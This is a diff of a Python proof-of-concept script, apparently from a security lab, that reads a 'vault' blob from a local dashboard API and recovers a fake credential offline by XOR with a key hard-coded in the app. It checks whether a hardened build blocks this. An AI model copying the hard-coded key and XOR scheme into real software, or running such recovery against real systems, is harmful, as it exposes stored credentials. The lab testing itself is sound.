@@ -1,33 +1,37 @@
-"""PoC A02: Cryptographic failures - AES-ECB credential blob and hard-coded key.
+"""PoC A02 (F-02): Cryptographic failures - weak vault blob, key in the image.
 
-Fetches the "encrypted" vault blob, shows the repeated-block ECB signature,
-then decrypts it offline using the key baked into lab/dashboard/app.py.
+The vault "encrypts" the credential with a block-wise XOR under a key that is
+hard-coded in the dashboard image. Anyone who reads the blob can recover the
+credential offline with that key. The hardened build uses AES-256-GCM with a
+key that is not in the source, so this offline recovery fails.
 """
 
 from __future__ import annotations
 
-import json
-import urllib.request
+import _poc
 
-BASE = "http://127.0.0.1:8080"
-KEY = b"deploydash-static-key!!"
+# The key committed in lab/dashboard/app.py as STATIC_VAULT_KEY.
+STATIC_KEY = b"deploydash-static-key!!"
 
 
 def main() -> None:
-    req = urllib.request.Request(
-        f"{BASE}/api/vault", headers={"X-API-Key": "lead-bob-key-9121"}
+    _poc.banner("A02: read the vault blob and recover it offline")
+    status, body = _poc.call(
+        "GET", f"{_poc.DASHBOARD}/api/vault", headers={"X-API-Key": _poc.LEAD_KEY}
     )
-    with urllib.request.urlopen(req, timeout=5) as resp:
-        blob = json.load(resp)["blob"]
-    print(f"ciphertext: {blob}")
-    raw = bytes.fromhex(blob)
-    blocks = [raw[i : i + 8] for i in range(0, len(raw), 8)]
-    print(f"distinct 8-byte blocks: {len(set(blocks))}/{len(blocks)} (ECB leaks equality)")
+    if status != 200 or not isinstance(body, dict):
+        _poc.blocked(f"vault not readable: HTTP {status}")
+    raw = bytes.fromhex(body["blob"])
+    print(f"cipher reported by server: {body.get('cipher')}")
 
-    plain = bytes(b ^ KEY[i % 8] for i, b in enumerate(raw))
-    print(f"decrypted credential: {plain.decode(errors='replace')!r}")
-    assert b"AKIA-FAKE" in plain, "credential not recovered - PoC failed"
-    print("PoC A02: credential recovered from ECB blob: SUCCESS")
+    blocks = [raw[i : i + 8] for i in range(0, len(raw), 8)]
+    print(f"distinct 8-byte blocks: {len(set(blocks))}/{len(blocks)} (equality leaks under ECB)")
+    recovered = bytes(b ^ STATIC_KEY[i % 8] for i, b in enumerate(raw))
+    print(f"offline decryption with the image key: {recovered.decode(errors='replace')!r}")
+
+    if b"AKIA-FAKE" in recovered:
+        _poc.succeed("credential recovered from the vault blob with the baked-in key")
+    _poc.blocked("credential not recovered; the image key does not decrypt the blob")
 
 
 if __name__ == "__main__":
